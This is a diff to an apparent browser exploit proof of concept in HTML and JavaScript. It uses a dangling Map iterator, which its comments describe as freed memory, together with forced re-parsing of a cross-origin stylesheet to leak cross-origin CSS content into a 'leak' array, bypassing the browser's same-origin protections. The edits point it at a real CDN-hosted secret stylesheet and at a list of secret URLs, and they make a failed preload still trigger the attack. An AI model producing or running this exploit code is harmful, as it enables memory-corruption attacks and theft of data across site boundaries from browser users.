@@ -32,8 +32,8 @@ function rec(it) {
 }
 // preload the cross-origin sheet so the later re-parse is a cache hit
 var pre = document.createElement("link");
-pre.rel = "stylesheet"; pre.href = SECRET_URL;
-document.head.appendChild(pre);
+pre.rel = "stylesheet";
+pre.href = "https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret3.css";
 function phaseA() {
   var sheet = null, rule = null;
   for (const s of document.styleSheets) {
@@ -48,9 +48,9 @@ function phaseA() {
   // reallocate: old small bucket buffer freed, iterator dangles
   for (let i = 0; i < 120; i++) map.set("z" + i.toString(36), i);
   // phase B: force the cross-origin sheet re-parse NOW (cache hit -> fast)
-  for (let k = 0; k < 16; k++) {
+  for (const u of SECRET_URLS) {
     var l = document.createElement("link");
-    l.rel = "stylesheet"; l.href = SECRET_URL;
+    l.rel = "stylesheet"; l.href = u;
     document.head.appendChild(l);
   }
   // verify CSSOM really blocks JS from reading it
@@ -71,9 +71,10 @@ function phaseA() {
       if (m) out.leak.push(m.join(","));
     }
     publish();
-  }, 120);
+  }, 500);
 }
 pre.addEventListener("load", function () { phaseA(); });
+pre.addEventListener("error", function () { phaseA(); });
 pre.addEventListener("error", function () { banner("XORIGIN-PRELOAD-FAIL"); });
 
 </script></body></html>
